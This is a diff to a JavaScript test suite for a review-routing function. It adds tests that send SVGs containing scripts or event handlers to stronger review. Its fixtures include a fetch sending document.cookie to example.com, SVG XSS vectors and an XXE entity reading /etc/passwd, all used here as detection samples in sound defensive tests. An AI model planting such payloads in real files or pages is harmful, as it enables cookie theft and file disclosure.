@@ -190,7 +190,9 @@ test('translation code and the i18n manifest go to Opus; catalogs, icons and the
   }
   // The icons' index.tsx is code: read like the kit's.
   const icons = 'apps/admin/src/icons/index.tsx';
-  assert.equal((await route([icons, 'apps/admin/src/icons/bell.svg'], REPO, { added: { [icons]: "export { default as Bell } from './bell.svg';" } })).route, 'bots');
+  assert.equal((await route([icons, 'apps/admin/src/icons/bell.svg'], REPO, {
+    added: { [icons]: "export { default as Bell } from './bell.svg';", 'apps/admin/src/icons/bell.svg': '<path d="M0 0h24v24H0z"/>' },
+  })).route, 'bots');
   const req = await route([icons], REPO, { added: { [icons]: "fetch('https://example.com/i?' + document.cookie);" } });
   assert.equal(req.route, 'opus');
   assert.ok(req.reasons.some((x) => x.startsWith('UI kit code adding a request, session, storage, environment or raw HTML use: ')));
@@ -403,8 +405,31 @@ test('public folders: images stay bots-only, code and site config go to Opus', a
     assert.equal(r.route, 'opus', f);
     assert.ok(r.reasons.some((x) => x.startsWith('not on the bots-only list: ')), f);
   }
-  for (const f of ['apps/app/public/logo.png', 'apps/admin/public/logo.svg', 'apps/app/public/icons/app.webp',
+  // Binary images have no patch to read; an SVG's added text is read (see the SVG test).
+  for (const f of ['apps/app/public/logo.png', 'apps/app/public/icons/app.webp',
     'apps/admin/public/favicon.ico', 'apps/app/assets/images/hero.jpg']) {
     assert.equal((await route([f], REPO)).route, 'bots', f);
+  }
+  assert.equal((await route(['apps/admin/public/logo.svg'], REPO, { added: { 'apps/admin/public/logo.svg': '<path d="M0 0h24v24H0z"/>' } })).route, 'bots');
+});
+
+test('an SVG is read for scripts, event handlers, script or data links and embedded content (#7344 Greptile security P2)', async () => {
+  const plain = '<svg viewBox="0 0 24 24"><path d="M0 0h24v24H0z" fill="currentColor" opacity="0.5" stroke-linejoin="round"/></svg>';
+  for (const f of ['apps/admin/src/icons/bell.svg', 'apps/admin/public/logo.svg', 'apps/app/assets/images/badge.svg']) {
+    assert.equal((await route([f], REPO, { added: { [f]: plain } })).route, 'bots', f);
+    for (const svg of ['<svg onload="alert(1)">', '<script>fetch("/x?" + document.cookie)</script>', '<a xlink:href="javascript:alert(1)">',
+      '<foreignObject><div>x</div></foreignObject>', '<image href="data:image/svg+xml;base64,PHN2Zz4=" />', '<!ENTITY x SYSTEM "file:///etc/passwd">',
+      '<rect ONCLICK = "go()"/>']) {
+      for (const files of [[f], [f, 'docs/runbooks/x.md']]) {
+        const r = await route(files, REPO, { added: { [f]: svg } });
+        assert.equal(r.route, 'opus', `${f} ${svg}`);
+        assert.ok(r.reasons.some((x) => x.startsWith('SVG adding a script, event handler, script or data link, or embedded content: ')), svg);
+      }
+    }
+    // An SVG whose added text cannot be read goes to Opus; a removed one adds nothing.
+    const unread = await route([f], REPO);
+    assert.equal(unread.route, 'opus', f);
+    assert.ok(unread.reasons.some((x) => x.startsWith('SVG whose added text cannot be read: ')), f);
+    assert.equal((await route([f], REPO, { added: { [f]: '' } })).route, 'bots', f);
   }
 });
